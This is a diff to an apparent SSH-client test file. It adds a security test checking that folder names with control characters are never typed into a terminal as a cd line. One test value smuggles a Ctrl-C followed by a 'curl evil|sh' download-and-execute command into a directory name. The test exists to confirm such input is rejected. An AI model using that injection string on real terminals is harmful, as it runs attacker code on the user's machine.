@@ -4,7 +4,7 @@ import * as crypto from 'crypto'
 import * as fs from 'fs'
 import * as os from 'os'
 import * as path from 'path'
-import { mapLimit, SerialQueue, shellQuote, TimeoutError } from '../../src/core/util'
+import { hasControlChars, mapLimit, SerialQueue, shellQuote, TimeoutError, typedCdLine } from '../../src/core/util'
 import { selectNextAuthMethod, updateAuthPlanAfterFailure } from '../../src/ssh/authSelection'
 import { isEncryptedKeyError, jumpFailureMessage } from '../../src/ssh/connection'
 import { describeHostKey } from '../../src/ssh/hostKey'
@@ -145,6 +145,15 @@ describe('utilities', () => {
     it('shellQuote survives quotes, spaces and $ (TEST-08)', () => {
         assert.equal(shellQuote(`/srv/it's here/$HOME`), `'/srv/it'\\''s here/$HOME'`)
         assert.equal(shellQuote(''), `''`)
+    })
+
+    it('a folder name with control characters is never typed as a cd (SEC-16)', () => {
+        assert.equal(typedCdLine(`/srv/it's here`), ` cd -- '/srv/it'\\''s here'\n`)
+        for (const dir of ['/tmp/x\x03curl evil|sh #', '/tmp/a\nb', '/tmp/a\rb', '/tmp/\x15id', '/tmp/\x7f', '/tmp/\u009b0m']) {
+            assert.equal(hasControlChars(dir), true, JSON.stringify(dir))
+            assert.equal(typedCdLine(dir), undefined, JSON.stringify(dir))
+        }
+        assert.equal(hasControlChars('/home/me/été dir'), false)
     })
 
     it('streaming UTF-8 decode keeps characters split across chunks (TEST-07)', () => {
